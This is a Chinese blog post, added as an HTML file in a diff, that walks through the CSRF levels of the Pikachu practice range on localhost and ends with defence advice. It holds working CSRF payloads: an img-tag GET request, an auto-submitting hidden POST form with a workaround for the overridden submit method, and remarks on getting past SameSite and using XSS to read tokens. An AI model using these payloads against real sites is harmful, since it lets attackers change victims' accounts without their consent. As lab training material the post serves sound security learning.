@@ -1,0 +1,319 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="utf-8">
+  
+  
+  <title>Pikachu CSRF | JMJ</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+  <meta name="description" content="以下是 Pikachu 靶场的 CSRF 部分的通关过程。">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Pikachu CSRF">
+<meta property="og:url" content="https://jmj-xyn.github.io/2026/11/26/ch5-4-pikachu-csrf/index.html">
+<meta property="og:site_name" content="JMJ">
+<meta property="og:description" content="以下是 Pikachu 靶场的 CSRF 部分的通关过程。">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_csrf/CSRF_GET_%E7%99%BB%E5%BD%95%E9%A1%B5%E9%9D%A2.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_csrf/CSRF_GET_%E4%BF%AE%E6%94%B9%E5%89%8D%E8%B5%84%E6%96%99.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_csrf/CSRF_GET_%E6%94%BB%E5%87%BB%E9%A1%B5%E9%9D%A2.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_csrf/CSRF_GET_%E4%BF%AE%E6%94%B9%E5%90%8E%E8%B5%84%E6%96%99.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_csrf/CSRF_POST_%E7%99%BB%E5%BD%95%E9%A1%B5%E9%9D%A2.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_csrf/CSRF_POST_%E4%BF%AE%E6%94%B9%E5%89%8D%E8%B5%84%E6%96%99.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_csrf/CSRF_POST_%E6%94%BB%E5%87%BB%E9%A1%B5%E9%9D%A2.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_csrf/CSRF_POST_%E6%94%BB%E5%87%BB%E5%90%8E%E8%B7%B3%E8%BD%AC.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_csrf/CSRF_POST_%E4%BF%AE%E6%94%B9%E5%90%8E%E8%B5%84%E6%96%99.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_csrf/CSRF_TOKEN_%E7%99%BB%E5%BD%95%E9%A1%B5%E9%9D%A2.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_csrf/CSRF_TOKEN_%E4%BF%AE%E6%94%B9%E9%A1%B5%E9%9D%A2.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_csrf/CSRF_TOKEN_token%E9%94%99%E8%AF%AF%E8%B5%84%E6%96%99%E6%9C%AA%E5%8F%98.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_csrf/CSRF_TOKEN_%E5%B8%A6token%E4%BF%AE%E6%94%B9%E6%88%90%E5%8A%9F.png">
+<meta property="article:published_time" content="2026-11-26T11:00:00.000Z">
+<meta property="article:modified_time" content="2026-11-26T11:02:52.633Z">
+<meta property="article:author" content="JMJ">
+<meta property="article:tag" content="CSRF">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_csrf/CSRF_GET_%E7%99%BB%E5%BD%95%E9%A1%B5%E9%9D%A2.png">
+  
+    <link rel="alternate" href="/atom.xml" title="JMJ" type="application/atom+xml">
+  
+  
+    <link rel="shortcut icon" href="/favicon.png">
+  
+  
+  
+<link rel="stylesheet" href="/css/style.css">
+
+  
+    
+<link rel="stylesheet" href="/fancybox/jquery.fancybox.min.css">
+
+  
+  
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/fork-awesome@1.2.0/css/fork-awesome.min.css">
+
+<meta name="generator" content="Hexo 8.1.2"></head>
+
+<body>
+  <div id="container">
+    <div id="wrap">
+      <header id="header">
+  <div id="banner"></div>
+  <div id="header-outer" class="outer">
+    <div id="header-title" class="inner">
+      <h1 id="logo-wrap">
+        <a href="/" id="logo">JMJ</a>
+      </h1>
+      
+    </div>
+    <div id="header-inner" class="inner">
+      <nav id="main-nav">
+        <a id="main-nav-toggle" class="nav-icon"><span class="fa fa-bars"></span></a>
+        
+          <a class="main-nav-link" href="/">Home</a>
+        
+          <a class="main-nav-link" href="/archives">Archives</a>
+        
+      </nav>
+      <nav id="sub-nav">
+        
+        
+          <a class="nav-icon" href="/atom.xml" title="RSS 订阅"><span class="fa fa-rss"></span></a>
+        
+        <a class="nav-icon nav-search-btn" title="搜索"><span class="fa fa-search"></span></a>
+      </nav>
+      <div id="search-form-wrap">
+        <form action="//google.com/search" method="get" accept-charset="UTF-8" class="search-form"><input type="search" name="q" class="search-form-input" placeholder="搜索"><button type="submit" class="search-form-submit">&#xF002;</button><input type="hidden" name="sitesearch" value="https://JMJ-xyn.github.io"></form>
+      </div>
+    </div>
+  </div>
+</header>
+
+      <div class="outer">
+        <section id="main"><article id="post-ch5-4-pikachu-csrf" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/11/26/ch5-4-pikachu-csrf/" class="article-date">
+  <time class="dt-published" datetime="2026-11-26T11:00:00.000Z" itemprop="datePublished">2026-11-26</time>
+</a>
+    
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 class="p-name article-title" itemprop="headline name">
+      Pikachu CSRF
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <p>以下是 Pikachu 靶场的 CSRF 部分的通关过程。</p>
+<span id="more"></span>
+
+<h1 id="实验环境信息"><a href="#实验环境信息" class="headerlink" title="实验环境信息"></a>实验环境信息</h1><ul>
+<li><strong>操作系统</strong>：Windows 11</li>
+<li><strong>靶场环境</strong>：Docker 部署的 Pikachu 容器（映射到本地 <code>http://127.0.0.1:8765</code>）</li>
+<li><strong>浏览器</strong>：Chrome</li>
+<li><strong>辅助环境</strong>：本地 Node.js 静态页面，监听 <code>http://localhost:8899</code>，用来模拟攻击者站点</li>
+</ul>
+<hr>
+<p><em>(以下开始记录通关实战…)</em></p>
+<h1 id="实验过程"><a href="#实验过程" class="headerlink" title="实验过程"></a>实验过程</h1><h2 id="CSRF-GET"><a href="#CSRF-GET" class="headerlink" title="CSRF(GET)"></a>CSRF(GET)</h2><p>先用 <code>vince / 123456</code> 登录 GET 版 CSRF 页面。</p>
+<p><img src="/../ch5_image_src_pikachu_csrf/CSRF_GET_%E7%99%BB%E5%BD%95%E9%A1%B5%E9%9D%A2.png" alt="CSRF GET 登录页面"></p>
+<p>登录后进入个人资料页，当前资料是 <code>boy / 18626545453 / chain / vince@pikachu.com</code>。</p>
+<p><img src="/../ch5_image_src_pikachu_csrf/CSRF_GET_%E4%BF%AE%E6%94%B9%E5%89%8D%E8%B5%84%E6%96%99.png" alt="CSRF GET 修改前资料"></p>
+<p>这一关的修改资料接口用 GET 传参，参数为 <code>sex</code>、<code>phonenum</code>、<code>add</code>、<code>email</code>、<code>submit</code>：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://localhost:8765/vul/csrf/csrfget/csrf_get_edit.php?sex=girl&amp;phonenum=13800000000&amp;add=hacked&amp;email=hacked%40evil.com&amp;submit=submit</span><br></pre></td></tr></table></figure>
+
+<p>构造一个“正常”的图片页面，把真正的图片地址换成上面这个修改资料的 GET 请求：</p>
+<figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="tag">&lt;<span class="name">h2</span>&gt;</span>今日份的猫图<span class="tag">&lt;/<span class="name">h2</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">p</span>&gt;</span>下面是一张很普通的图片，页面打开时浏览器会自动去加载它。<span class="tag">&lt;/<span class="name">p</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">img</span> <span class="attr">src</span>=<span class="string">&quot;http://localhost:8765/vul/csrf/csrfget/csrf_get_edit.php?sex=girl&amp;phonenum=13800000000&amp;add=hacked&amp;email=hacked%40evil.com&amp;submit=submit&quot;</span>&gt;</span></span><br></pre></td></tr></table></figure>
+
+<p>把页面挂到 <code>http://localhost:8899/csrf-get.html</code>，用已经登录的浏览器访问。</p>
+<p><img src="/../ch5_image_src_pikachu_csrf/CSRF_GET_%E6%94%BB%E5%87%BB%E9%A1%B5%E9%9D%A2.png" alt="CSRF GET 攻击页面"></p>
+<p>页面看起来只是一张加载失败的图片，但浏览器已经带着 vince 的 Cookie 把 GET 请求发给了靶场。回到资料页刷新，资料变成了 <code>girl / 13800000000 / hacked / hacked@evil.com</code>。</p>
+<p><img src="/../ch5_image_src_pikachu_csrf/CSRF_GET_%E4%BF%AE%E6%94%B9%E5%90%8E%E8%B5%84%E6%96%99.png" alt="CSRF GET 修改后资料"></p>
+<p>GET 型 CSRF 的利用成本最低，一个 <code>&lt;img&gt;</code>、一个链接，甚至一个 302 跳转都能完成。修改资料这类操作本来就不应该用 GET。</p>
+<h2 id="CSRF-POST"><a href="#CSRF-POST" class="headerlink" title="CSRF(POST)"></a>CSRF(POST)</h2><p>POST 版需要先登录，账号还是 <code>vince / 123456</code>。</p>
+<p><img src="/../ch5_image_src_pikachu_csrf/CSRF_POST_%E7%99%BB%E5%BD%95%E9%A1%B5%E9%9D%A2.png" alt="CSRF POST 登录页面"></p>
+<p>登录后看到默认资料。</p>
+<p><img src="/../ch5_image_src_pikachu_csrf/CSRF_POST_%E4%BF%AE%E6%94%B9%E5%89%8D%E8%B5%84%E6%96%99.png" alt="CSRF POST 修改前资料"></p>
+<p>POST 接口是 <code>/vul/csrf/csrfpost/csrf_post_edit.php</code>，参数和 GET 版一样，只是放进了请求体。攻击页面用一个自动提交的表单：</p>
+<figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line"><span class="tag">&lt;<span class="name">form</span> <span class="attr">id</span>=<span class="string">&quot;evil&quot;</span> <span class="attr">action</span>=<span class="string">&quot;http://localhost:8765/vul/csrf/csrfpost/csrf_post_edit.php&quot;</span> <span class="attr">method</span>=<span class="string">&quot;POST&quot;</span>&gt;</span></span><br><span class="line">  <span class="tag">&lt;<span class="name">input</span> <span class="attr">name</span>=<span class="string">&quot;sex&quot;</span> <span class="attr">value</span>=<span class="string">&quot;girl&quot;</span>&gt;</span></span><br><span class="line">  <span class="tag">&lt;<span class="name">input</span> <span class="attr">name</span>=<span class="string">&quot;phonenum&quot;</span> <span class="attr">value</span>=<span class="string">&quot;13900000000&quot;</span>&gt;</span></span><br><span class="line">  <span class="tag">&lt;<span class="name">input</span> <span class="attr">name</span>=<span class="string">&quot;add&quot;</span> <span class="attr">value</span>=<span class="string">&quot;hacked&quot;</span>&gt;</span></span><br><span class="line">  <span class="tag">&lt;<span class="name">input</span> <span class="attr">name</span>=<span class="string">&quot;email&quot;</span> <span class="attr">value</span>=<span class="string">&quot;hacked@evil.com&quot;</span>&gt;</span></span><br><span class="line">  <span class="tag">&lt;<span class="name">input</span> <span class="attr">type</span>=<span class="string">&quot;hidden&quot;</span> <span class="attr">name</span>=<span class="string">&quot;submit&quot;</span> <span class="attr">value</span>=<span class="string">&quot;submit&quot;</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;/<span class="name">form</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">script</span>&gt;</span><span class="language-javascript"></span></span><br><span class="line"><span class="language-javascript">  <span class="title class_">HTMLFormElement</span>.<span class="property"><span class="keyword">prototype</span></span>.<span class="property">submit</span>.<span class="title function_">call</span>(<span class="variable language_">document</span>.<span class="title function_">getElementById</span>(<span class="string">&#x27;evil&#x27;</span>));</span></span><br><span class="line"><span class="language-javascript"></span><span class="tag">&lt;/<span class="name">script</span>&gt;</span></span><br></pre></td></tr></table></figure>
+
+<p>这里有个小坑：表单里有一个 <code>name=&quot;submit&quot;</code> 的字段，它会覆盖 <code>form.submit</code> 方法，直接写 <code>form.submit()</code> 会报 <code>not a function</code>，所以用 <code>HTMLFormElement.prototype.submit.call(form)</code> 调用原生方法。另外服务端用 <code>isset($_POST[&#39;submit&#39;])</code> 判断是否提交，隐藏的 <code>submit</code> 字段不能省。</p>
+<p><img src="/../ch5_image_src_pikachu_csrf/CSRF_POST_%E6%94%BB%E5%87%BB%E9%A1%B5%E9%9D%A2.png" alt="CSRF POST 攻击页面"></p>
+<p>访问攻击页面后，表单自动提交并跳转到靶场。</p>
+<p><img src="/../ch5_image_src_pikachu_csrf/CSRF_POST_%E6%94%BB%E5%87%BB%E5%90%8E%E8%B7%B3%E8%BD%AC.png" alt="CSRF POST 攻击后跳转"></p>
+<p>刷新资料页，资料已经变成 <code>girl / 13900000000 / hacked / hacked@evil.com</code>。</p>
+<p><img src="/../ch5_image_src_pikachu_csrf/CSRF_POST_%E4%BF%AE%E6%94%B9%E5%90%8E%E8%B5%84%E6%96%99.png" alt="CSRF POST 修改后资料"></p>
+<p>POST 型比 GET 型多一步构造表单，但只要用户访问攻击页面，同样不需要知道原密码就能改资料。</p>
+<p>补充一点：这里的攻击页面和靶场都在 <code>localhost</code>，只是端口不同，Cookie 属于同一个 site，所以能顺利复现。真实跨站场景下，浏览器默认的 <code>SameSite=Lax</code> 会拦截跨站 POST 携带 Cookie；遇到这种情况，攻击者往往会尝试 GET 型、子域、旧浏览器或用户主动降低 SameSite 限制等条件。</p>
+<h2 id="CSRF-Token"><a href="#CSRF-Token" class="headerlink" title="CSRF Token"></a>CSRF Token</h2><p>Token 版的登录页面和前面一样。</p>
+<p><img src="/../ch5_image_src_pikachu_csrf/CSRF_TOKEN_%E7%99%BB%E5%BD%95%E9%A1%B5%E9%9D%A2.png" alt="CSRF Token 登录页面"></p>
+<p>进入修改资料页面，服务端会生成一个随机 token，放在隐藏域里，提交时和 Session 里的 token 比对。</p>
+<p><img src="/../ch5_image_src_pikachu_csrf/CSRF_TOKEN_%E4%BF%AE%E6%94%B9%E9%A1%B5%E9%9D%A2.png" alt="CSRF Token 修改页面"></p>
+<p>先不带正确 token，只带一个错误的 <code>token=wrong</code> 发起修改：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://localhost:8765/vul/csrf/csrftoken/token_get_edit.php?sex=girl&amp;phonenum=13700000000&amp;add=hacked&amp;email=hacked%40evil.com&amp;token=wrong&amp;submit=submit</span><br></pre></td></tr></table></figure>
+
+<p>请求被拒绝，资料仍然是默认值。</p>
+<p><img src="/../ch5_image_src_pikachu_csrf/CSRF_TOKEN_token%E9%94%99%E8%AF%AF%E8%B5%84%E6%96%99%E6%9C%AA%E5%8F%98.png" alt="CSRF Token 错误资料未变"></p>
+<p>从当前页面的隐藏域里取出真实 token，再发一次请求，这次修改成功，资料变成 <code>girl / 13700000000 / hacked / hacked@evil.com</code>。</p>
+<p><img src="/../ch5_image_src_pikachu_csrf/CSRF_TOKEN_%E5%B8%A6token%E4%BF%AE%E6%94%B9%E6%88%90%E5%8A%9F.png" alt="CSRF Token 带token修改成功"></p>
+<p>Token 防御的关键是 token 必须随机、和用户 Session 绑定，并且服务端每次都要校验。攻击者从自己的页面无法读取目标站点的 token，所以伪造的请求会失败。不过如果站点同时存在 XSS，攻击者可以先读页面里的 token 再发请求，这时候 Token 也挡不住，需要配合 HttpOnly、CSP 等措施。</p>
+<h2 id="防御建议"><a href="#防御建议" class="headerlink" title="防御建议"></a>防御建议</h2><ul>
+<li>修改资料、转账、改密码等敏感操作不要用 GET，统一用 POST，并且校验 <code>Origin</code> &#x2F; <code>Referer</code>。</li>
+<li>使用 CSRF Token，token 要随机、绑定 Session、一次性或有时效，并且服务端强制校验。</li>
+<li>Cookie 设置 <code>SameSite=Lax</code> 或 <code>Strict</code>，敏感操作再加 <code>Secure</code>、<code>HttpOnly</code>。</li>
+<li>不要用 <code>GET</code> 请求做任何会改变服务端状态的操作；GET 应该是幂等的。</li>
+</ul>
+
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://jmj-xyn.github.io/2026/11/26/ch5-4-pikachu-csrf/" data-id="cuidbwsyMKnkOUVxjsuGNvK8W" data-title="Pikachu CSRF" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+  <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/CSRF/" rel="tag">CSRF</a></li></ul>
+
+    </footer>
+  </div>
+  
+    
+<nav id="article-nav">
+  
+    <a href="/2026/11/26/ch5-5-pikachu-sqli/" id="article-nav-newer" class="article-nav-link-wrap">
+      <strong class="article-nav-caption">前一篇</strong>
+      <div class="article-nav-title">
+        
+          Pikachu SQL-Inject
+        
+      </div>
+    </a>
+  
+  
+    <a href="/2026/11/24/ch5-3-pikachu-xss/" id="article-nav-older" class="article-nav-link-wrap">
+      <strong class="article-nav-caption">后一篇</strong>
+      <div class="article-nav-title">Pikachu XSS</div>
+    </a>
+  
+</nav>
+
+  
+</article>
+
+
+</section>
+        
+          <aside id="sidebar">
+  
+    
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">标签</h3>
+    <div class="widget">
+      <ul class="tag-list" itemprop="keywords"><li class="tag-list-item"><a class="tag-list-link" href="/tags/CSRF/" rel="tag">CSRF</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/RCE/" rel="tag">RCE</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/SQL%E6%B3%A8%E5%85%A5/" rel="tag">SQL注入</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/XSS/" rel="tag">XSS</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB/" rel="tag">文件包含</a></li></ul>
+    </div>
+  </div>
+
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">标签云</h3>
+    <div class="widget tagcloud">
+      <a href="/tags/CSRF/" style="font-size: 10px;">CSRF</a> <a href="/tags/RCE/" style="font-size: 10px;">RCE</a> <a href="/tags/SQL%E6%B3%A8%E5%85%A5/" style="font-size: 10px;">SQL注入</a> <a href="/tags/XSS/" style="font-size: 10px;">XSS</a> <a href="/tags/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB/" style="font-size: 10px;">文件包含</a>
+    </div>
+  </div>
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">归档</h3>
+    <div class="widget">
+      <ul class="archive-list"><li class="archive-list-item"><a class="archive-list-link" href="/archives/2026/12/">十二月 2026</a></li><li class="archive-list-item"><a class="archive-list-link" href="/archives/2026/11/">十一月 2026</a></li><li class="archive-list-item"><a class="archive-list-link" href="/archives/2026/10/">十月 2026</a></li></ul>
+    </div>
+  </div>
+
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">最新文章</h3>
+    <div class="widget">
+      <ul>
+        
+          <li>
+            <a href="/2026/12/02/ch5-7-pikachu-file-inclusion/">Pikachu File Inclusion</a>
+          </li>
+        
+          <li>
+            <a href="/2026/12/02/ch5-6-pikachu-rce/">Pikachu RCE</a>
+          </li>
+        
+          <li>
+            <a href="/2026/11/26/ch5-5-pikachu-sqli/">Pikachu SQL-Inject</a>
+          </li>
+        
+          <li>
+            <a href="/2026/11/26/ch5-4-pikachu-csrf/">Pikachu CSRF</a>
+          </li>
+        
+          <li>
+            <a href="/2026/11/24/ch5-3-pikachu-xss/">Pikachu XSS</a>
+          </li>
+        
+      </ul>
+    </div>
+  </div>
+
+  
+</aside>
+        
+      </div>
+      <footer id="footer">
+  
+  <div class="outer">
+    <div id="footer-info" class="inner">
+      
+      &copy; 2026 JMJ<br>
+      Powered by <a href="https://hexo.io/" target="_blank">Hexo</a>
+    </div>
+  </div>
+</footer>
+
+    </div>
+    <nav id="mobile-nav">
+  
+    <a href="/" class="mobile-nav-link">Home</a>
+  
+    <a href="/archives" class="mobile-nav-link">Archives</a>
+  
+</nav>
+    
+
+
+<script src="/js/jquery-3.6.4.min.js"></script>
+
+
+
+  
+<script src="/fancybox/jquery.fancybox.min.js"></script>
+
+
+
+
+<script src="/js/script.js"></script>
+
+
+
+
+
+  </div>
+</body>
+</html>
